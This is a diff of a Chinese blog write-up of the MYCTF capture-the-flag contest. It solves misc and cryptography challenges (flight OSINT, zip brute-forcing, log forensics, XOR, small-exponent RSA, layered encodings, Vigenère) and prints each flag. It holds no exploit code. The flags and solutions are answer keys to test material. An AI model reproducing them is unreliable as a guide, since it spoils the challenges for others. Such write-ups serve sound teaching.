+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795694063291-a9205375-841e-4f47-b764-43b80ba8907d.png"
-                      width="355" height="221" title="" crop="0,0,1,1" id="u53fddc51" class="ne-image"
-                >
-
+                     data-src="/images/myctf-80.png"
+                      alt="图80"
+                ></p>
 <p> **flag：**MYCTF{Be_Car1fui_t0_RArrrrrr}</p>
 <h3 id="哈尔滨之旅"><a href="#哈尔滨之旅" class="headerlink" title="哈尔滨之旅"></a>哈尔滨之旅</h3><p>偷看kivvs的动态，在评论里找到base64编码：</p>
-<p><font style="color:rgb(0, 0, 0);">TVlDVEZ7SGFyYmluX21lYWxfdGFzdGVfc2 9fZ29vZH0&#x3D;</font></p>
+<p>TVlDVEZ7SGFyYmluX21lYWxfdGFzdGVfc2 9fZ29vZH0&#x3D;</p>
 <p>**flag：**MYCTF{Harbin_meal_taste_so_good}</p>
-<h3 id="逮捕邪恶小恐龙"><a href="#逮捕邪恶小恐龙" class="headerlink" title="逮捕邪恶小恐龙"></a>逮捕邪恶小恐龙</h3><img  
+<h3 id="逮捕邪恶小恐龙"><a href="#逮捕邪恶小恐龙" class="headerlink" title="逮捕邪恶小恐龙"></a>逮捕邪恶小恐龙</h3><p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796122382221-7cdcf286-cd14-4061-bae0-1d44ffc7b8b5.png"
-                      width="294" height="182" title="" crop="0,0,1,1" id="ua4f841a2" class="ne-image"
-                >
-
-<p><font style="color:rgb(0, 0, 0);background-color:rgb(204, 235, 255);">先根据对面飞机的编号结合图片下面11月6号晚上6点对应查询</font></p>
-<p><font style="color:rgb(0, 0, 0);background-color:rgb(204, 235, 255);">这里使用软件如下：</font></p>
-<img  
+                     data-src="/images/myctf-81.png"
+                      alt="图81"
+                ></p>
+<p>先根据对面飞机的编号结合图片下面11月6号晚上6点对应查询</p>
+<p>这里使用软件如下：</p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/jpeg/70512367/1796122462346-c3470272-2d2d-46d7-a99b-8750c4732c18.jpeg"
-                      width="442.5" height="960" title="" crop="0,0,1,1" id="u1536d324" class="ne-image"
-                >
-
-<img  
+                     data-src="/images/myctf-82.jpg"
+                      alt="图82"
+                ></p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/jpeg/70512367/1796122519567-2e2b1cb5-3a18-4498-8c37-fb81d086e0c3.jpeg"
-                      width="442.5" height="960" title="" crop="0,0,1,1" id="uc785b1d5" class="ne-image"
-                >
-
+                     data-src="/images/myctf-83.jpg"
+                      alt="图83"
+                ></p>
 <p>可以看到这一架飞机，晚上7点钟的时候还在合肥新桥</p>
 <p>从6点~7点这个时间段，其一直在合肥新桥。</p>
 <p>因此可以确定出发点为合肥新桥。</p>
 <p>再对应搜索广州的机场，这里只搜索到了广州白云机场</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/jpeg/70512367/1796122574202-d5d3e325-46b5-4e0a-99ae-5dce3a236891.jpeg"
-                      width="442.5" height="960" title="" crop="0,0,1,1" id="u2d922cdb" class="ne-image"
-                >
-
-<img  
+                     data-src="/images/myctf-84.jpg"
+                      alt="图84"
+                ></p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/jpeg/70512367/1796122582857-ace2aadb-a0f3-4cbb-819f-90088d04aa6c.jpeg"
-                      width="540" height="1172" title="" crop="0,0,1,1" id="u86d92b82" class="ne-image"
-                >
-
+                     data-src="/images/myctf-85.jpg"
+                      alt="图85"
+                ></p>
 <p>根据图片上飞机机翼是深圳航空。</p>
 <p>这里结合出发时间确定为6:40出发这一辆。</p>
 <p>这里直接输入的航班号是错的，正确结果为共享航班第一个。</p>
-<p>**FLAG：**MYCTF{CA7908}	</p>
+<p>**FLAG：**MYCTF{CA7908}</p>
 <h3 id="终端机"><a href="#终端机" class="headerlink" title="终端机"></a>终端机</h3><p>网页AI直出：</p>
 <p>其实这里利用16进制编辑器打开，可以发现里面的终端打印部分，这里主要是终端打印知识。</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795695241779-aad715d4-c15c-4161-a8a9-5ca75afc36a4.png"
-                      width="764" title="" crop="0,0,1,1" id="uec5a37a0" class="ne-image"
-                >
-
+                     data-src="/images/myctf-86.png"
+                      alt="图86"
+                ></p>
 <h3 id="moonlight-archive"><a href="#moonlight-archive" class="headerlink" title="moonlight_archive"></a>moonlight_archive</h3><p>压缩包爆破：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795695289939-7ce7d720-ab43-41d9-8583-92bfea2c3013.png"
-                      width="468" title="" crop="0,0,1,1" id="u8625f18b" class="ne-image"
-                >
-
+                     data-src="/images/myctf-87.png"
+                      alt="图87"
+                ></p>
 <p><strong>flag：MYCTF{6_d1g1ts_1s_n0t_4_p4ssw0rd}</strong></p>
-<h3 id="lost-coordinates"><a href="#lost-coordinates" class="headerlink" title="lost_coordinates"></a><strong>lost_coordinates</strong></h3><p>**图片查看器获得真实的时间：**<strong>2024-10-06</strong></p>
-<hr>
-<img  
+<h3 id="lost-coordinates"><a href="#lost-coordinates" class="headerlink" title="lost_coordinates"></a><strong>lost_coordinates</strong></h3><p><strong>图片查看器获得真实的时间：2024-10-06</strong></p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795695959694-5f2ba9e6-9b65-491c-b957-4974176a85da.png"
-                      width="530" height="187" title="" crop="0,0,1,1" id="ucd0d6805" class="ne-image"
-                >
-
+                     data-src="/images/myctf-88.png"
+                      alt="图88"
+                ></p>
 <p><strong>根据文档中提示询问AI，这里得到地名</strong></p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795695967129-ebbaba6c-39bc-4e5d-9074-c0b8c57d7ad5.png"
-                      width="1012" title="" crop="0,0,1,1" id="ueba37bfa" class="ne-image"
-                >
-
+                     data-src="/images/myctf-89.png"
+                      alt="图89"
+                ></p>
 <p><strong>flag：MYCTF{wushantianfeng_20241006}</strong></p>
 <h3 id="午夜404"><a href="#午夜404" class="headerlink" title="午夜404"></a>午夜404</h3><p>这里要要对被加密的二进制文件进行解密，这里按照文档里面的解密规则，在三分日志里找到解密的<strong>key</strong></p>
 <p><strong>首先</strong></p>
 <p>看web服务器上的用户的操作记录：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796134600110-40da59d9-02f4-4702-b351-11c2c8e20180.png"
-                      width="457" height="146" title="" crop="0,0,1,1" id="Dz9V9" class="ne-image"
-                >
-
+                     data-src="/images/myctf-90.png"
+                      alt="图90"
+                ></p>
 <p>这里发现有用户进学校PUT上传文件，而且后面存在异常访问，这里复制文件名</p>
-<p>:::color4<br>%4C%30%67%5F%54%72%34%63%33.php</p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>%4C%30%67%5F%54%72%34%63%33.php</p>
+</blockquote>
 <p>先URL解码看看：</p>
-<p>:::color3<br><font style="color:#DF2A3F;">L0g_Tr4c3</font>.php</p>
-<p>:::</p>
-<p>这里的<font style="color:#DF2A3F;">L0g_Tr4c3</font>部分明显符合密钥形式</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>L0g_Tr4c3.php</p>
+</blockquote>
+<p>这里的L0g_Tr4c3部分明显符合密钥形式</p>
 <p><strong>再看SSH</strong>的登录日志：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796134882478-2dd1086a-86b2-4c18-aef4-baac47c17b4c.png"
-                      width="323" height="122" title="" crop="0,0,1,1" id="XKzbg" class="ne-image"
-                >
-
+                     data-src="/images/myctf-91.png"
+                      alt="图91"
+                ></p>
 <p>这里发现登录者账号名，这里明显为密钥的形式：</p>
-<p>:::color3<br><strong>n1ght_0ps</strong></p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p><strong>n1ght_0ps</strong></p>
+</blockquote>
 <p><strong>最后看PHP端</strong>：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796135015279-b73041a9-3bcd-4fb1-9d50-c6c25962c61a.png"
-                      width="802" title="" crop="0,0,1,1" id="QwL8i" class="ne-image"
-                >
-
+                     data-src="/images/myctf-92.png"
+                      alt="图92"
+                ></p>
 <p>这里发现有异常键名报错：</p>
-<p>:::color3<br><strong>dbg_trace</strong></p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p><strong>dbg_trace</strong></p>
+</blockquote>
 <p>最后得到密钥：</p>
-<p>:::color1<br><strong>L0g_Tr4c3n1ght_0psdbg_trace</strong></p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p><strong>L0g_Tr4c3n1ght_0psdbg_trace</strong></p>
+</blockquote>
 <p>文本要求32个字节，这里只有27个字节，因此转化成HEX在后面补10个零</p>
 <p><strong>4c30675f54723463336e316768745f3070736462675f74726163650000000000</strong></p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1795961793696-3de254e2-8751-49ae-9e08-31b2010213af.png"
-                      width="1172" title="" crop="0,0,1,1" id="tgC6h" class="ne-image"
-                >
-
+                     data-src="/images/myctf-93.png"
+                      alt="图93"
+                ></p>
 <h3 id="赏金猎人"><a href="#赏金猎人" class="headerlink" title="赏金猎人"></a>赏金猎人</h3><p>这个题没有什么好说的，就是利用规则一直刷分然后并列第一就可以拿到flag了：</p>
 <p>这里一直选择分最高的漏洞提交，并且每次都要退赛再参加刷回归分：</p>
 <h3 id="phantom-zip"><a href="#phantom-zip" class="headerlink" title="phantom_zip"></a>phantom_zip</h3><p>这里直接使用16进制编辑器打开：</p>
 <p>在考前的地方发现base64编码</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796135485051-378a6d27-afc4-4d51-9520-f231a0fd92fd.png"
-                      width="540" title="" crop="0,0,1,1" id="Fslhe" class="ne-image"
-                >
-
+                     data-src="/images/myctf-94.png"
+                      alt="图94"
+                ></p>
 <p>在最后面发现解密规则和16进制密钥，这里是异或加密</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796135510308-bdbfe8a6-ff7c-4a37-9699-162eb6642b01.png"
-                      width="539" height="405" title="" crop="0,0,1,1" id="GjPdp" class="ne-image"
-                >
-
+                     data-src="/images/myctf-95.png"
+                      alt="图95"
+                ></p>
 <p>在线异或解密工具：</p>
 <blockquote>
 <p><a class="link"   target="_blank" rel="noopener" href="https://www.toolhelper.cn/SymmetricEncryption/XOR" >https://www.toolhelper.cn/SymmetricEncryption/XOR<i class="fa-solid fa-arrow-up-right ml-[0.2em] font-light align-text-top text-[0.7em] link-icon"></i></a></p>
 </blockquote>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796135649836-9d7475dd-5a7f-49ce-8c42-76f08f419b31.png"
-                      width="944" title="" crop="0,0,1,1" id="ybLgQ" class="ne-image"
-                >
-
+                     data-src="/images/myctf-96.png"
+                      alt="图96"
+                ></p>
 <h3 id="月港夜航"><a href="#月港夜航" class="headerlink" title="月港夜航"></a>月港夜航</h3><p>没什么好说的就是玩游戏</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796196584398-adffd2ee-8b1e-4ff2-a8a5-e0781da48460.png"
-                      width="746" title="" crop="0,0,1,1" id="ub14994d6" class="ne-image"
-                >
-
-<img  
+                     data-src="/images/myctf-97.png"
+                      alt="图97"
+                ></p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796196595494-e92cc083-4b98-4101-81cd-52059e3f67a0.png"
-                      width="494" title="" crop="0,0,1,1" id="u0b728a12" class="ne-image"
-                >
-
-<img  
+                     data-src="/images/myctf-98.png"
+                      alt="图98"
+                ></p>
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796196614094-d3943034-18d5-4ebe-8fa2-4dedecc53f6a.png"
-                      width="507" height="161" title="" crop="0,0,1,1" id="u35579d73" class="ne-image"
-                >
-
+                     data-src="/images/myctf-99.png"
+                      alt="图99"
+                ></p>
 <h2 id="密码"><a href="#密码" class="headerlink" title="密码"></a>密码</h2><h3 id="RSA小指数"><a href="#RSA小指数" class="headerlink" title="RSA小指数"></a>RSA小指数</h3><p><strong>核心公式：</strong></p>
-<p><strong><font style="background-color:#FBDE28;">c &#x3D; mᵉ mod n</font></strong></p>
+<p><strong>c &#x3D; mᵉ mod n</strong></p>
 <p>这里<strong>mod</strong>是求模的过程，就是一直减后面的n，直到n大于前面的 <strong>mᵉ</strong>为止</p>
 <p>这里这个求模的过程就是其加密安全性的重要环境，因为<strong>mᵉ</strong>往往是一个及其大的天文数字减的n的次数更是数不胜数，因此在不知道减n的次数下，基本是不可能求出m的</p>
-<p>:::info<br><strong>注意：<strong>发现了吗，减了多少次n基本就是安全性的主要原因之一，但是在CTF做题中可能会出现一种很特殊的情况——RSA小指数，实际中e默认一般是</strong>65537</strong>其身为指数可以使<strong>mᵉ</strong>远远大于<strong>n</strong>，但是如果出题人刻意让<strong>e</strong>很小的情况下，而同时明文也很小，就可能导致<strong>mᵉ小于n</strong>，这样后面的求模就直接失效了，导致明文直接就是给密文开e次根就可以求出</p>
-<p>:::</p>
+<blockquote>
+<p><strong>信息</strong></p>
+<p><strong>注意：<strong>发现了吗，减了多少次n基本就是安全性的主要原因之一，但是在CTF做题中可能会出现一种很特殊的情况——RSA小指数，实际中e默认一般是</strong>65537</strong>其身为指数可以使<strong>mᵉ</strong>远远大于<strong>n</strong>，但是如果出题人刻意让<strong>e</strong>很小的情况下，而同时明文也很小，就可能导致<strong>mᵉ小于n</strong>，这样后面的求模就直接失效了，导致明文直接就是给密文开e次根就可以求出</p>
+</blockquote>
 <p>这里</p>
 <div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">n = <span class="number">15749752638652407739338570359923492741516647115332260564783326124222134438963248087531476647656887832406018377884514830931341615304526260799085914192042251894692758955014206525518249156740841359213731340172175762827828290728964930471370457236645536112399093174196685300038717493675565017547751189593072315301331920896510891867321237249794845599982257499026301182770276557902585859398690469144766139417334496601753262696874102235091587508309542270630607728653456993613258101223588890869000540977677336810987129027728156051718733043675153872334579998196309837783865232412376367391178769946549493971722513100848383954297</span></span><br><span class="line">e = <span class="number">3</span></span><br><span class="line">c = <span class="number">56921329381894557693529628786772939679733245535049944168690310301492394674140557605354405375131289863680381167853230396820710380776379713802411767394193703489848788731112410855970663895754116532667836314975241971156232081278021575038876161666755620025389568177953125</span></span><br></pre></td></tr></table></figure></div>
 
@@ -1777,72 +1735,74 @@ require 'common.php';
 <p>得到的m就是明文，<strong>注意</strong>这里得到的是整数ascii（十进制）因此需要先转成16进制的（注意不是直接使用16进制编码，而是整数的表达形式的转换）</p>
 <p>得到16进制：4d594354467b736d616c6c5f655f706c75735f6e6f5f70616464696e675f69735f7361647d</p>
 <p><strong>flag：MYCTF{small_e_plus_no_padding_is_sad}</strong></p>
-<h3 id="编码迷宫"><a href="#编码迷宫" class="headerlink" title="编码迷宫"></a>编码迷宫</h3><p>:::color1<br>NGM0YTQ3NDY0MTUyMzI1NDUwNGU1ODU3MzQ1YTU0NTM0NzU5MzI0NjM2MzU1NDQ3</p>
-<p>NGMzNTUxNTc0NTVhMzIzNzRmNGE1MTU4NDE1YTRjNGQ0ZDRlNTQ1ODRkNTk1NDQy</p>
-<p>NTA1NTNkM2QzZDNkM2QzZA&#x3D;&#x3D;</p>
-<p>:::</p>
+<h3 id="编码迷宫"><a href="#编码迷宫" class="headerlink" title="编码迷宫"></a>编码迷宫</h3><blockquote>
+<p><strong>提示</strong></p>
+<p>NGM0YTQ3NDY0MTUyMzI1NDUwNGU1ODU3MzQ1YTU0NTM0NzU5MzI0NjM2MzU1NDQ3<br>NGMzNTUxNTc0NTVhMzIzNzRmNGE1MTU4NDE1YTRjNGQ0ZDRlNTQ1ODRkNTk1NDQy<br>NTA1NTNkM2QzZDNkM2QzZA&#x3D;&#x3D;</p>
+</blockquote>
 <p><strong>base64解码</strong></p>
-<p>:::info<br>4c4a474641523254504e5857345a545347593246363554474c355157455a32374f4a5158415a4c4d4d4e54584d59544250553d3d3d3d3d3d</p>
-<p>:::</p>
+<blockquote>
+<p><strong>信息</strong></p>
+<p>4c4a474641523254504e5857345a545347593246363554474c355157455a32374f4a5158415a4c4d4d4e54584d59544250553d3d3d3d3d3d</p>
+</blockquote>
 <p><strong>Hex解码</strong></p>
-<p>:::success<br>LJGFAR2TPNXW4ZTSGY2F65TGL5QWEZ27OJQXAZLMMNTXMYTBPU&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;</p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>LJGFAR2TPNXW4ZTSGY2F65TGL5QWEZ27OJQXAZLMMNTXMYTBPU&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;&#x3D;</p>
+</blockquote>
 <p><strong>base32解码</strong></p>
-<p>:::warning<br>ZLPGS{onfr64_vf_abg_rapelcgvba}</p>
-<p>:::</p>
+<blockquote>
+<p><strong>注意</strong></p>
+<p>ZLPGS{onfr64_vf_abg_rapelcgvba}</p>
+</blockquote>
 <p><strong>凯撒密码偏移13或者说Rot13</strong></p>
-<p>:::color4<br>MYCTF{base64_is_not_encryption}</p>
-<p>:::</p>
+<blockquote>
+<p><strong>提示</strong></p>
+<p>MYCTF{base64_is_not_encryption}</p>
+</blockquote>
 <h3 id="结算表里的暗号"><a href="#结算表里的暗号" class="headerlink" title="结算表里的暗号"></a>结算表里的暗号</h3><p>根据提示可以知道考点为**维吉尼亚密码，**这里使用在线工具一一对应尝试：</p>
 <p>最后确定正确密文为：<strong>payload_beta</strong>列；正确密钥为：<strong>shifts_alpha</strong>列</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796491292550-fda89013-a721-4af7-88c0-d9f0b689bdb8.png"
-                      width="1102" title="" crop="0,0,1,1" id="u494a8916" class="ne-image"
-                >
-
+                     data-src="/images/myctf-100.png"
+                      alt="图100"
+                ></p>
 <h3 id="未知位移的凯撒"><a href="#未知位移的凯撒" class="headerlink" title="未知位移的凯撒"></a>未知位移的凯撒</h3><p>按照顺序排列：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794565601347-516e670f-efcd-4992-b6d3-ab6830746614.png"
-                      width="770" title="" crop="0,0,1,1" id="u81639a18" class="ne-image"
-                >
-
+                     data-src="/images/myctf-101.png"
+                      alt="图101"
+                ></p>
 <p>这里随波逐流直接出（懒得算偏移）</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794565592494-7603cabc-caeb-4f68-bfe9-2cb2a6c32fd6.png"
-                      width="301" height="300" title="" crop="0,0,1,1" id="u073de95f" class="ne-image"
-                >
-
+                     data-src="/images/myctf-102.png"
+                      alt="图102"
+                ></p>
 <h3 id="重复密钥异或"><a href="#重复密钥异或" class="headerlink" title="重复密钥异或"></a>重复密钥异或</h3><p>根据已知明文和密文直接得到密钥：5a 13 77 e1</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794565892109-ace0503a-0fec-4f50-b9d5-e8a6059cb9b4.png"
-                      width="698" title="" crop="0,0,1,1" id="u6eea34c3" class="ne-image"
-                >
-
+                     data-src="/images/myctf-103.png"
+                      alt="图103"
+                ></p>
 <p>再直接用密钥解码：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1794565931582-f91294d5-3be0-4910-abfc-380a9d4caaf3.png"
-                      width="986" title="" crop="0,0,1,1" id="uad3e767e" class="ne-image"
-                >
-
+                     data-src="/images/myctf-104.png"
+                      alt="图104"
+                ></p>
 <h3 id="凯撒的日记-·-第三卷"><a href="#凯撒的日记-·-第三卷" class="headerlink" title="凯撒的日记 · 第三卷"></a>凯撒的日记 · 第三卷</h3><p>这里看了一下clues.txt，就是从本质上说这题依旧是考察凯撒密码，不过出题人加了一点阅读理解在里面：</p>
 <p>就是在diary.html里面有12个书页，其每个书页上面都有一句加密的密文，然后flag是由每个书页的明文的首字母组成：</p>
-<img  
+<p><img  
                      lazyload
                      src="/images/loading.svg"
-                     data-src="https://cdn.nlark.com/yuque/0/2026/png/70512367/1796651164006-216b53bb-c351-413a-84ec-7962ec0ad560.png"
-                      width="647" height="357" title="" crop="0,0,1,1" id="u3c6b59d1" class="ne-image"
-                >
-
+                     data-src="/images/myctf-105.png"
+                      alt="图105"
+                ></p>
 <p>且每一个书页上的偏移量都不同，其是按照规律来的：将书页序号以奇偶性分两成两条链：</p>
 <div class="code-container" data-rel="Shell"><figure class="iseeu highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">1,3,5,7,9,11</span><br><span class="line">2,4,6,8,10,12</span><br></pre></td></tr></table></figure></div>
 
@@ -1867,7 +1827,7 @@ require 'common.php';
         
             <li>
                 <strong>更新于
-                    :</strong> 2026-12-12 17:56:06
+                    :</strong> 2026-12-12 18:22:35
             </li>
         
         <li>
@@ -1889,6 +1849,18 @@ require 'common.php';
 		</div>
 		
 
+		
+		<ul class="post-tags-box text-lg mt-1.5 flex-wrap justify-center flex md:hidden">
+			
+			<li class="tag-item mx-0.5">
+				<a href="/tags/Writeup/">#Writeup</a>&nbsp;
+			</li>
+			
+			<li class="tag-item mx-0.5">
+				<a href="/tags/MYCTF/">#MYCTF</a>&nbsp;
+			</li>
+			
+		</ul>
 		
 
 		
